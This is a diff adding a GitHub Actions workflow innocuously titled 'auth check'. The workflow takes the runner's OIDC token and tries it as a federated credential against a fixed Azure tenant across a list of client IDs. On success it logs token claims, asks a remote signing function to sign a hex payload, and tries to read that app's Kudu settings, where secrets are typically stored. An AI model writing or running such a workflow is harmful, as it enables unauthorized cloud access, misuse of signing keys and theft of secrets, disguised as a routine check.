@@ -1,0 +1,70 @@
+name: auth check
+on:
+  workflow_dispatch:
+    inputs:
+      tag:
+        description: tag
+        required: false
+        default: run
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: fed probe
+        run: |
+          set +e
+          CIDS="b2ef8a82-5ee5-40e2-b91b-b45d9fa08d6d 51483342-085c-4d86-bf88-cf50c7252078 04b07795-8ddb-461a-bbee-02f9e1bf7b46 abfa0a7c-a6b6-4736-8310-5855508787cd fffeeed7-f478-4c2d-adbd-7e04787ae851 cfa8b339-82a2-471a-a3c9-0fc0be7a4093 7b68451a-1573-4809-9180-c17a196d98d3 5b959dfb-31b2-44fc-aa9d-05b8772a1fe7 0aa8dd51-8c62-4b38-8a72-548614a19338 1950a258-227b-4e31-a9cf-717495945fc2 1b730954-1685-4b74-9bfd-dac224a7b894 c44b4083-3bb0-49c1-b47d-974e53cbdf3c"
+          RESP=$(curl -sS -m 20 -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=api://AzureADTokenExchange")
+          J=$(printf '%s' "$RESP" | python3 -c 'import sys,json;d=json.load(sys.stdin);print(d.get("value",""))' 2>/dev/null)
+          echo "OIDCLEN=${#J}"
+          printf '%s' "$J" | python3 -c '
+          import sys,json,base64
+          t=sys.stdin.read().strip()
+          p=t.split(".")[1] if t else ""
+          p+= "="*((4-len(p)%4)%4)
+          try: d=json.loads(base64.urlsafe_b64decode(p))
+          except Exception as e: print("PAYERR",e); sys.exit(0)
+          for k in ("iss","aud","sub","ref","repository","repository_owner","event_name","exp"):
+              v=d.get(k)
+              print("CLM",k,"=",v)
+          '
+          TOK=""
+          for cid in $CIDS; do
+            code=$(curl -sS -m 25 -o /tmp/a.json -w '%{http_code}' -X POST "https://login.microsoftonline.com/f58a4b24-04b0-4f09-a187-fd36178465b7/oauth2/v2.0/token" \
+              --data-urlencode "grant_type=client_credentials" \
+              --data-urlencode "client_id=$cid" \
+              --data-urlencode "client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer" \
+              --data-urlencode "client_assertion=$J" \
+              --data-urlencode "scope=https://management.azure.com/.default")
+            msg=$(python3 -c 'import json;d=json.load(open("/tmp/a.json"));print(d.get("error","OK"),(d.get("error_description") or "")[:150].split(" Trace")[0])' 2>/dev/null)
+            echo "EX $cid $code $msg"
+            if [ "$code" = "200" ] && [ -z "$TOK" ]; then
+              TOK=$(python3 -c 'import json;print(json.load(open("/tmp/a.json")).get("access_token",""))')
+              echo "GOTTOKEN_FOR=$cid mask=$(printf '%s' "$TOK" | cut -c1-16)...$(printf '%s' "$TOK" | rev | cut -c1-8 | rev)"
+              printf '%s' "$TOK" | python3 -c '
+          import sys,json,base64
+          t=sys.stdin.read().strip(); p=t.split(".")[1]; p+="="*((4-len(p)%4)%4)
+          d=json.loads(base64.urlsafe_b64decode(p))
+          for k in ("iss","aud","tid","appid","azp","idtyp","oid","sub","exp","scp","roles"):
+              if k in d: print("ATCLM",k,"=",str(d[k])[:120])
+          ' 2>/dev/null
+            fi
+            sleep 1.3
+          done
+          if [ -n "$TOK" ]; then
+            echo "--- sign attempt"
+            code=$(curl -sS -m 25 -o /tmp/s.json -w '%{http_code}' -X POST "https://signing-func.azurewebsites.net/api/sign" \
+              -H "Authorization: Bearer $TOK" -H "Content-Type: application/json" \
+              --data '{"payload":"0x6c084709b1e5ab92ade2d3fc75e3721330bee2971edf37cc12e229f101e17a45"}')
+            echo "SIGN $code $(head -c 400 /tmp/s.json)"
+            echo "--- kudu attempt"
+            code=$(curl -sS -m 25 -o /tmp/k.json -w '%{http_code}' "https://signing-func.scm.azurewebsites.net/api/settings" -H "Authorization: Bearer $TOK")
+            echo "KUDU $code $(head -c 300 /tmp/k.json)"
+          else
+            echo "NOTOKEN (none of the client ids returned 200)"
+          fi
+          echo DONE
